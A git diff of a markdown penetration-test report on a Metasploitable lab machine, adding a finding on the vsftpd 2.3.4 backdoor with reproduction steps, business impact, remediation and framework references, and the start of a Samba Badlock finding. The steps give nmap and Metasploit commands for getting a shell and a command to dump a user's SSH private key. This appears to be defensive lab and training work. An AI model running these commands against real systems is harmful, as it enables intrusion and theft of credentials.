@@ -25,7 +25,7 @@ Methadology:     PTES (Penetration Testing Execution Standard)
 
 For this project, I assessed the security of a Metasploitable virtual machine using a hybrid approach of **manual testing** (enumeration, exploitation, and validation) and **automated scanning with Tenable Nessus**. All testing was done in an isolated network with no connection to production systems.
 
-I chose four vulnerabilities to report in detail: two I discovered through manual testing and two that Nessus identified. I then **manually exploited all four** to confirm they were real and to understand their impact.
+I choose vulnerabilities across all risk definitions to report in detail: some discovered through manual testing and some through Nessus. I then attempt to **manually exploit all vulnerabilities** to confirm they were real and to understand their impact.
 
 ---
 
@@ -51,6 +51,104 @@ I chose four vulnerabilities to report in detail: two I discovered through manua
 
 The machine uses an outdated version of the vsftpd (Very Secure FTP Daemon) service that has an intentionally injected a backdoor vulnerability in the source code packages. 
 
+
+### `$ Reproduction Steps:`
+
+1. **Reconnaissance:** Perform a **Service & Version** scan using Nmap to identify open ports and services on the target machine.
+   ```bash
+   Terminal Commands:
+   
+   i. nmap -sV <Target Machine IP> -T4
+
+   Notes:
+   
+   - Observe that the Nmap scan provides an array of open ports and running services, along with the service versions.
+   - Note that FTP (File Transfer Protocol) port 21 is open and running the outdated vsftpd-version 2.3.4
+   ```
+  <p align="center">
+  <img src="./vsftpd_Screenshots/Nmap_Port_Service_&_Version_Scan.png" alt="Nmap Scan Results" width="900" />
+</p>
+   
+2. **Weaponisation:** Launch Metasploit Framework and find the `vsftpd_234_backdoor` exploit.
+   ```bash
+   Terminal Commands:
+   
+   i.   msfconsole
+   ii.  search vsftpd
+
+   Notes:
+   
+   - Note the publicly available Backdoor Command Execution Exploit for vsftpd 2.3.4
+   ```
+   <p align="center">
+    <img src="./vsftpd_Screenshots/Finding_vsftpd_exploit_on_Metasploit_Framework.png" alt="Metasploit Framework" width="900" />
+</p>
+
+3. **Exploitation:** Use the available `vsftpd_234_backdoor` module, and set the necessary parameters for execution, execute the exploit.
+    ```bash
+   Terminal Commands:
+   
+   i.    use 1
+   ii.   set RHOSTS <Target Machine IP>
+   iii.  set LHOST <Attacker Machine IP>
+   iv.   run
+
+   Notes:
+   
+   - Observe that the backdoor exploit triggers the vulnerability in vsftpd that creates a session for the attacker and grants shell access, allowing for command execution on the target machine.
+   ```
+   <p align="center">
+    <img src="./vsftpd_Screenshots/Use_of_vsftpd_234_backdoor_exploit.png" alt="Nmap Scan Results" width="900" />
+</p>
+    
+4. **Post Exploitation:** Use the available reverse shell to navigate the machine file system, find and enumerate sensitive user or system data.
+    ```bash
+   Terminal Commands:
+   
+   i.    ls
+   ii.   pwd
+   iii.  cd /home/msfadmin 
+   iv.   ls .ssh
+   v.    cat .ssh/id_rsa         (Dump ssh private key)
+   ```
+   <p align="center">
+    <img src="./vsftpd_Screenshots/File_system_enumeration.png" alt="File System Enumeration" width="900" />
+     
+    <img src="./vsftpd_Screenshots/Sensitive_ssh_file_enumeration.png" alt="File Enumeration" width="900" />
+
+    <img src="./vsftpd_Screenshots/Dumping_ssh_private_key.png" alt="Credential Dump" width="900" />
+</p>
+    
+### `$ Business Impact:`
+
+An attacker could take complete control of the server, using only a publicly available exploit. Because vsftpd runs with root privileges, the attacker would gain unrestricted access to everything on the system, including customer data, credentials, configuration files, and private keys, and could modify or delete data, install persistent backdoors, or deploy ransomware that disrupts operations. A compromised host would also allow the attacker to establish a trusted foothold to move laterally and attack other systems on the internal network. A breach through this vector could trigger regulatory non-compliance, legal costs, and a loss of customer trust.
+
+### `$ Remediation:`
+
+- **Upgrade** to a current, supported vsftpd release from a trusted source.
+- **Verify software integrity** before installing, using vendor-provided checksums or GPG signatures, and avoid downloading binaries or source from unofficial mirrors.
+- **Replace plain FTP** with an encrypted alternative such as SFTP or FTPS, since FTP sends credentials and data in cleartext.
+- **Apply least privilege:** run network services as unprivileged users and enable chroot or sandboxing options so a compromise does not automatically become root access.
+
+### `~ Recommended Frameworks`
+
+**NIST**
+- SP 800-40 Rev. 4: Guide to Enterprise Patch Management Planning (https://csrc.nist.gov/publications/detail/sp/800-40/rev-4/final)
+- SP 800-53 Rev. 5: Security and Privacy Controls (https://csrc.nist.gov/publications/detail/sp/800-53/rev-5/final)
+
+**OWASP**
+- Top 10 2025, A03: Software Supply Chain Failures (https://owasp.org/Top10/2025/A03_2025-Software_Supply_Chain_Failures/)
+- Top 10 2021, A06: Vulnerable and Outdated Components (https://owasp.org/Top10/2021/A06_2021-Vulnerable_and_Outdated_Components/)
+
+---
+
+### Finding 2 (Nessus): `Samba Badlock`
+
+**Risk Rating:** ` High `
+
+**Description:** 
+
+The version of Samba, a CIFS/SMB server for Linux and Unix, running on the remote host is affected by a flaw, known as Badlock, that exists in the Security Account Manager (SAM) and Local Security Authority (Domain Policy) (LSAD) protocols due to improper authentication level negotiation over Remote Procedure Call (RPC) channels.
 
 ### `$ Reproduction Steps:`
 
